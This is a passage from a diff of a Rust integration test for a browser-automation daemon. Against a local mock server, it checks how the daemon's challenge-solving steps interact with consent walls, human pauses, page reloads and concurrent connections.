+                    call.answer(ChallengeSolveResult::default()).unwrap();
+                } else {
+                    panic!("unexpected URL: {}", req.url);
+                }
+            }
+        });
+
+        let run = collie
+            .start()
+            .settings(
+                Settings::new()
+                    .set(egress::PRIVATE_RANGES, vec!["127.0.0.1".to_owned()])
+                    .set(consent::ON_WALL, consent::OnWall::Ask)
+                    .set(timeout::CHALLENGE_WAIT, Duration::from_millis(120))
+                    .set(timeout::CHALLENGE, Duration::from_secs(20))
+                    .set(timeout::PLUGIN, Duration::from_secs(8))
+                    .set(timeout::HUMAN_PAUSE, Some(Duration::from_secs(60)))
+                    .set(session::recovery::HUMAN_PAUSE, true),
+            )
+            .await
+            .unwrap();
+        let run_id = run.id().to_string();
+
+        let unattended = run
+            .new_session()
+            .settings(Settings::new().set(session::recovery::HUMAN_PAUSE, false))
+            .await
+            .unwrap();
+
+        // 1. Blocker 3: unrelated Connection calling `page.add_init_script` during Step 4.
+        let p_init = unattended.new_page().await.unwrap();
+        let p_init_id = p_init.id().0.clone();
+        let ep_init = endpoint.clone();
+        let tok_init = token.clone();
+        let rid_init = run_id.clone();
+        let init_entered_u = Arc::clone(&init_solver_entered);
+        let init_arrived_u = Arc::clone(&init_unrelated_arrived);
+        let unrelated_init_task = tokio::task::spawn_blocking(move || {
+            let mut other = DaemonClient::opened(
+                &ep_init,
+                &Hello::needing(Product::Collie)
+                    .surface(Surface::Rust)
+                    .token(&tok_init),
+            );
+            assert!(init_entered_u.wait(Duration::from_secs(15)));
+            other.send(&json!({
+                "jsonrpc": "2.0",
+                "id": 1,
+                "method": "page.add_init_script",
+                "params": { "page_id": p_init_id, "function": "() => {}" },
+            }));
+            // Pipelined `run.usage` on the same Connection proves the Daemon
+            // already received and dispatched `page.add_init_script`.
+            let usage = other.call(2, "run.usage", &json!({ "run_id": rid_init }));
+            assert!(usage["error"].is_null(), "{usage}");
+            init_arrived_u.open();
+            // Keep Connection open until the page closes (which ends `page.add_init_script`).
+            let _ = other.next();
+        });
+        let err_init = p_init.goto(&unrelated_init_url).await.unwrap_err();
+        assert_eq!(err_init.code(), ErrorCode::CHALLENGE_UNSOLVED, "{err_init}");
+        let d_init: ChallengeUnsolvedDetails = err_init.details().unwrap();
+        assert_solver_step(&d_init, ChallengeStepOutcome::NotCleared, "not_cleared");
+        p_init.close().await.unwrap();
+        unrelated_init_task.await.unwrap();
+
+        // 2. Blocker 4A: solver `page.goto("/cleared")` + `solved: true` clears the challenge.
+        let p_clear = unattended.new_page().await.unwrap();
+        let resp_clear = p_clear
+            .goto(&solver_goto_clear_url)
+            .await
+            .unwrap()
+            .expect("cleared document response");
+        assert_eq!(resp_clear.status(), 200);
+        assert!(
+            resp_clear.url().ends_with("/cleared"),
+            "expected /cleared: {}",
+            resp_clear.url()
+        );
+        p_clear.close().await.unwrap();
+
+        // 3. Review Blocker 1: `consent.on_wall: ask` during solver `page.goto` opens ZERO Human pauses.
+        let p_consent = run.new_page().await.unwrap();
+        let err_consent = p_consent.goto(&solver_goto_consent_url).await.unwrap_err();
+        assert_eq!(
+            err_consent.code(),
+            ErrorCode::CHALLENGE_UNSOLVED,
+            "{err_consent}"
+        );
+        let d_consent: ChallengeUnsolvedDetails = err_consent.details().unwrap();
+        assert_solver_step(
+            &d_consent,
+            ChallengeStepOutcome::NeedsHumanRefused,
+            "page_url_changed",
+        );
+        assert!(
+            d_consent
+                .steps
+                .iter()
+                .all(|s| s.step != ChallengeStep::HumanPause),
+            "consent.on_wall: ask during Step 4 must NOT open HumanPause: {d_consent:?}"
+        );
+        p_consent.close().await.unwrap();
+
+        // 4. Blocker 4B: `page.reload()` (`Destination::Reload`) + unchanged `solved: true`
+        //    reloads fixed URL (rotating Ray ID) and confirms Human pause cleanly.
+        let p_reload = run.new_page().await.unwrap();
+        let p_reload_id = p_reload.id().0.clone();
+        let first_ok = p_reload
+            .goto(&reload_unchanged_url)
+            .await
+            .unwrap()
+            .expect("initial 200 OK");
+        assert_eq!(first_ok.status(), 200);
+        let reload_person_endpoint = endpoint.clone();
+        let reload_person_token = token.clone();
+        let person_task = tokio::task::spawn_blocking(move || {
+            let mut person = DaemonClient::opened(
+                &reload_person_endpoint,
+                &Hello::needing(Product::Collie)
+                    .surface(Surface::Cli)
+                    .token(&reload_person_token),
+            );
+            let mut id = 0_i64;
+            let item =
+                wait_for_human_pause_item(&mut person, &mut id, "reload-unchanged", |item| {
+                    item["details"]["page"] == json!(p_reload_id)
+                        && item["details"]["step"] == json!("challenge")
+                });
+            assert_eq!(item["kind"], json!("human_pause"), "{item}");
+            id += 1;
+            let ans = person.call(
+                id,
+                "page.pause_answer",
+                &json!({ "page_id": p_reload_id, "answer": "decline" }),
+            );
+            assert_eq!(ans["result"]["accepted"], json!(true), "{ans}");
+        });
+        let err_reload = p_reload.reload().await.unwrap_err();
+        person_task.await.unwrap();
+        assert_eq!(
+            err_reload.code(),
+            ErrorCode::CHALLENGE_UNSOLVED,
+            "{err_reload}"
+        );
+        let d_reload: ChallengeUnsolvedDetails = err_reload.details().unwrap();
+        assert_solver_step(
+            &d_reload,
+            ChallengeStepOutcome::NotCleared,
+            "still_challenge",
+        );
+        assert!(
+            d_reload
+                .steps
+                .iter()
+                .all(|s| s.outcome != ChallengeStepOutcome::NeedsHumanRefused),
+            "unchanged page.reload() must NOT falsely refuse HumanPause: {d_reload:?}"
+        );
+        assert!(
+            d_reload
+                .steps
+                .iter()
+                .any(|s| s.step == ChallengeStep::HumanPause),
+            "unchanged page.reload() must enter HumanPause: {d_reload:?}"
+        );
+        p_reload.close().await.unwrap();
+
+        // 5. Obs #1 (Invariant 5A): `page.pause` during Step 4 refuses solver and parks unrelated Connection.
+        let p_pause = unattended.new_page().await.unwrap();
+        let p_pause_id = p_pause.id().0.clone();
+        let unrelated_pause_endpoint = endpoint.clone();
+        let unrelated_pause_token = token.clone();
+        let unrelated_pause_run_id = run_id.clone();
+        let pause_entered_u = Arc::clone(&pause_solver_entered);
+        let pause_arrived_u = Arc::clone(&pause_unrelated_arrived);
+        let pause_finished_u = Arc::clone(&pause_unrelated_finished);
+        let p_pause_id_u = p_pause_id.clone();
+        let unrelated_pause_task = tokio::task::spawn_blocking(move || {
+            let mut other = DaemonClient::opened(
+                &unrelated_pause_endpoint,
+                &Hello::needing(Product::Collie)
+                    .surface(Surface::Rust)
+                    .token(&unrelated_pause_token),
+            );
+            assert!(pause_entered_u.wait(Duration::from_secs(15)));
+            other.send(&json!({
+                "jsonrpc": "2.0",
+                "id": 1,
+                "method": "page.pause",
+                "params": { "page_id": p_pause_id_u, "reason": "unrelated-pause" },
+            }));
+            let usage = other.call(2, "run.usage", &json!({ "run_id": unrelated_pause_run_id }));
+            assert!(usage["error"].is_null(), "{usage}");
+            pause_arrived_u.open();
+            let reply = other
+                .next()
+                .expect("unrelated page.pause reply after ladder ends");
+            pause_finished_u.store(true, Ordering::SeqCst);
+            reply
+        });
+
+        let err_pause = p_pause.goto(&pause_gate_url).await.unwrap_err();
+        assert_eq!(
+            err_pause.code(),
+            ErrorCode::CHALLENGE_UNSOLVED,
+            "{err_pause}"
+        );
+        // Now that the ladder exited, the parked unrelated `page.pause` opens in Needs you.
+        let answer_pause_endpoint = endpoint.clone();
+        let answer_pause_token = token.clone();
+        let p_pause_id_a = p_pause_id.clone();
+        tokio::task::spawn_blocking(move || {
+            let mut person = DaemonClient::opened(
+                &answer_pause_endpoint,
+                &Hello::needing(Product::Collie)
+                    .surface(Surface::Cli)
+                    .token(&answer_pause_token),
+            );
+            let mut id = 0_i64;
+            let item = wait_for_human_pause_item(&mut person, &mut id, "unrelated-pause", |item| {
+                item["details"]["page"] == json!(p_pause_id_a)
+                    && item["summary"] == json!("unrelated-pause")
+            });
+            assert_eq!(item["kind"], json!("human_pause"), "{item}");
+            id += 1;
+            let ans = person.call(
+                id,
+                "page.pause_answer",
+                &json!({ "page_id": p_pause_id_a, "answer": "done" }),
+            );
+            assert_eq!(ans["result"]["accepted"], json!(true), "{ans}");
+        })
+        .await
+        .unwrap();
+        let unrelated_pause_reply = unrelated_pause_task.await.unwrap();
+        assert!(
+            unrelated_pause_reply["error"].is_null(),
+            "unrelated page.pause must succeed once ladder finishes: {unrelated_pause_reply}"
+        );
+        assert!(pause_unrelated_finished.load(Ordering::SeqCst));
+        p_pause.close().await.unwrap();
+
+        run.finish().await.unwrap();
+        collie.close().await.unwrap();
+        handler_task.await.unwrap();
     });
 }
